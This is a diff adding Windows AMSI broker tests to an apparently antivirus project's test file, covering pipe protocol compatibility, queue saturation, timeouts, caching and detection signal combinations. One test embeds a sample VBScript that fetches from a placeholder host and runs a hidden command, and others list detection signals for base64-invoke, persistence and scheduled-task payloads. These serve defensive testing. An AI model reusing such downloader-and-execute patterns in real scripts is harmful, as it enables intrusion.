@@ -3,21 +3,28 @@
 from __future__ import annotations
 
 import ctypes
+import os
 import threading
 import time
 import uuid
 from ctypes import wintypes as win
 
 from dreamav.amsi import (
+    FLAG_CONTENT_TRUNCATED,
     GENERIC_READ,
     GENERIC_WRITE,
     INVALID_HANDLE_VALUE,
     OPEN_EXISTING,
+    RESPONSE,
     STATUS_DETECTED,
     STATUS_ERROR,
     STATUS_NOT_DETECTED,
     AmsiBroker,
     _kernel32,
+    _read_exact,
+    _write_exact,
+    decode_response,
+    encode_request_v1,
     engine_scanner,
     scan_via_pipe,
 )
@@ -245,3 +252,234 @@ def test_engine_scanner_blocks_high_confidence_script_signals() -> None:
     benign = engine_scanner(lambda: ScriptEngine(["ps_hidden"], 0.10))
     result = benign(b"x", "a.ps1")
     assert result[0] == STATUS_NOT_DETECTED
+
+
+def _send_raw(payload: bytes, pipe: str, timeout_s: float = 2.0) -> tuple[bytes, int, int, bytes]:
+    deadline = time.monotonic() + timeout_s
+    handle = INVALID_HANDLE_VALUE
+    while time.monotonic() < deadline:
+        if _kernel32.WaitNamedPipeW(pipe, 100):
+            handle = _kernel32.CreateFileW(
+                pipe, GENERIC_READ | GENERIC_WRITE, 0, None, OPEN_EXISTING, 0, None)
+            if handle not in (INVALID_HANDLE_VALUE, 0, None):
+                break
+        time.sleep(0.01)
+    assert handle not in (INVALID_HANDLE_VALUE, 0, None)
+    try:
+        _write_exact(handle, payload)
+        header = _read_exact(handle, RESPONSE.size, deadline + 2.0)
+        magic, version, status, _score, reason_len = RESPONSE.unpack(header)
+        body = _read_exact(handle, reason_len, deadline + 2.0) if reason_len else b""
+        return magic, version, status, body
+    finally:
+        _kernel32.CloseHandle(handle)
+
+
+def test_amsi_protocol_v2_metadata_and_event() -> None:
+    events: list[dict] = []
+    broker = AmsiBroker(
+        _pipe(),
+        scanner=lambda data, _name: (
+            (STATUS_DETECTED, 0.91, "metadata hit") if b"evil" in data
+            else (STATUS_NOT_DETECTED, 0.0, "clean")),
+        on_event=events.append,
+    )
+    try:
+        broker.start()
+        session = 0x123456789ABCDEF0
+        result = scan_via_pipe(
+            b"Write-Host evil", "payload.ps1", pipe_name=broker.pipe_name,
+            app_name="C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            flags=FLAG_CONTENT_TRUNCATED, session=session)
+        assert result["detected"] is True
+        assert result["protocol_version"] == 2
+        scan_event = [e for e in events if e.get("action") == "scan"][-1]
+        assert scan_event["app_name"].endswith("powershell.exe")
+        assert scan_event["session"] == session
+        assert scan_event["flags"] == FLAG_CONTENT_TRUNCATED
+        assert scan_event["client_pid"] == os.getpid()
+        status = broker.status()
+        assert status["protocol_version"] == 2
+        assert status["counts"]["truncated"] == 1
+        last_hit = status["last_hit"]
+        assert last_hit["app_name"].endswith("powershell.exe")
+        assert last_hit["truncated"] is True
+        assert last_hit["session"] == session
+    finally:
+        broker.stop()
+
+
+def test_amsi_protocol_v1_remains_compatible() -> None:
+    broker = AmsiBroker(
+        _pipe(),
+        scanner=lambda data, _name: (
+            (STATUS_DETECTED, 0.8, "old provider hit") if b"evil" in data
+            else (STATUS_NOT_DETECTED, 0.0, "clean")),
+    )
+    try:
+        broker.start()
+        magic, version, status, body = _send_raw(
+            encode_request_v1(b"old evil", "legacy.ps1"), broker.pipe_name)
+        assert magic == b"DAMR"
+        assert version == 1
+        assert status == STATUS_DETECTED
+        assert b"old provider hit" in body
+        decoded = decode_response(
+            RESPONSE.pack(magic, version, status, 800, len(body)) + body,
+            expected_version=1)
+        assert decoded["detected"] is True
+    finally:
+        broker.stop()
+
+
+def test_amsi_queue_saturation_fails_open() -> None:
+    entered = threading.Event()
+    gate = threading.Event()
+    results: list[tuple[int, float, str]] = []
+
+    def scanner(data, _name):
+        if data == b"slow":
+            entered.set()
+            gate.wait(2.0)
+            return STATUS_NOT_DETECTED, 0.0, "slow done"
+        return STATUS_DETECTED, 0.9, "fast"
+
+    broker = AmsiBroker(_pipe(), scanner=scanner, scan_workers=1,
+                        scan_queue_limit=1, timeout_s=2.0)
+    try:
+        broker.start()
+        worker = threading.Thread(
+            target=lambda: results.append(broker.scan(b"slow", "slow.ps1")))
+        worker.start()
+        assert entered.wait(1.0)
+        started = time.monotonic()
+        status, _score, reason = broker.scan(b"second", "second.ps1")
+        assert status == STATUS_ERROR
+        assert "队列繁忙" in reason
+        assert time.monotonic() - started < 0.5
+        assert broker.status()["counts"]["saturated"] == 1
+        gate.set()
+        worker.join(timeout=2.0)
+        assert results and results[0][0] == STATUS_NOT_DETECTED
+        deadline = time.monotonic() + 1.0
+        while broker.status()["pending_scans"] and time.monotonic() < deadline:
+            time.sleep(0.01)
+        assert broker.status()["pending_scans"] == 0
+    finally:
+        gate.set()
+        broker.stop()
+
+
+def test_amsi_queued_timeout_releases_pending_slot() -> None:
+    entered = threading.Event()
+    gate = threading.Event()
+    results: list[tuple[int, float, str]] = []
+
+    def scanner(data, _name):
+        if data == b"slow":
+            entered.set()
+            gate.wait(2.0)
+            return STATUS_NOT_DETECTED, 0.0, "slow done"
+        return STATUS_NOT_DETECTED, 0.0, "fast"
+
+    broker = AmsiBroker(_pipe(), scanner=scanner, scan_workers=1,
+                        scan_queue_limit=2, timeout_s=0.12)
+    try:
+        broker.start()
+        worker = threading.Thread(
+            target=lambda: results.append(broker.scan(b"slow", "slow.ps1")))
+        worker.start()
+        assert entered.wait(1.0)
+        status, _score, reason = broker.scan(b"queued", "queued.ps1")
+        assert status == STATUS_ERROR
+        assert "超时" in reason
+        assert broker.status()["pending_scans"] == 1
+        gate.set()
+        worker.join(timeout=2.0)
+        deadline = time.monotonic() + 1.0
+        while broker.status()["pending_scans"] and time.monotonic() < deadline:
+            time.sleep(0.01)
+        assert broker.status()["pending_scans"] == 0
+    finally:
+        gate.set()
+        broker.stop()
+
+
+def test_amsi_cache_clear_forces_rescan() -> None:
+    calls = {"n": 0}
+
+    def scanner(_data, _name):
+        calls["n"] += 1
+        return STATUS_NOT_DETECTED, 0.0, "clean"
+
+    broker = AmsiBroker(_pipe(), scanner=scanner)
+    try:
+        broker.start()
+        assert broker.scan(b"same", "a.ps1")[0] == STATUS_NOT_DETECTED
+        assert broker.scan(b"same", "a.ps1")[0] == STATUS_NOT_DETECTED
+        assert calls["n"] == 1
+        assert broker.clear_cache() == 1
+        assert broker.scan(b"same", "a.ps1")[0] == STATUS_NOT_DETECTED
+        assert calls["n"] == 2
+    finally:
+        broker.stop()
+
+
+def test_engine_scanner_new_critical_signals_and_combos() -> None:
+    class ScriptResult:
+        def __init__(self, signals, score):
+            self.verdict = type("V", (), {"value": "suspicious"})()
+            self.score = score
+            self.reasons = ["script"]
+            self.yara_hits = []
+            self.script = {"score": score, "signals": list(signals), "kind": "ps1"}
+
+    class ScriptEngine:
+        def __init__(self, signals, score):
+            self.result = ScriptResult(signals, score)
+
+        def scan_bytes(self, data, label, detached):
+            return self.result
+
+    for signal in ("file_association_hijack", "persist_wmi_event", "js_obfuscator_io"):
+        scanner = engine_scanner(lambda s=signal: ScriptEngine([s], 0.24))
+        assert scanner(b"x", "a.ps1")[0] == STATUS_DETECTED
+    for signals in (["ps_frombase64", "ps_iex"],
+                    ["vbs_shell_run", "http_object"],
+                    ["schtasks_payload", "schtasks_system"]):
+        scanner = engine_scanner(lambda sig=signals: ScriptEngine(sig, 0.30))
+        assert scanner(b"x", "a.ps1")[0] == STATUS_DETECTED
+    benign = engine_scanner(lambda: ScriptEngine(["ps_frombase64", "ps_hidden"], 0.10))
+    assert benign(b"x", "a.ps1")[0] == STATUS_NOT_DETECTED
+
+
+def test_engine_scanner_fallback_analyzes_vbs_without_script_field() -> None:
+    class Result:
+        verdict = type("V", (), {"value": "clean"})()
+        score = 0.1
+        reasons = []
+        yara_hits = []
+
+    class Engine:
+        def scan_bytes(self, data, label, detached):
+            return Result()
+
+    payload = (
+        b'Set sh = CreateObject("WScript.Shell")\r\n'
+        b'Set http = CreateObject("MSXML2.XMLHTTP")\r\n'
+        b'http.Open "GET", "http://example.invalid/payload", False\r\n'
+        b'sh.Run "cmd /c calc", 0, False\r\n'
+    )
+    status, score, reason = engine_scanner(lambda: Engine())(payload, "Script Block")
+    assert status == STATUS_DETECTED
+    assert score >= 0.35
+    assert "vbs" in reason.lower() or "vbs_shell_run" in reason
+
+
+def test_engine_scanner_factory_failure_is_error() -> None:
+    def broken_factory():
+        raise RuntimeError("engine unavailable")
+
+    status, _score, reason = engine_scanner(broken_factory)(b"x", "a.ps1")
+    assert status == STATUS_ERROR
+    assert "初始化失败" in reason
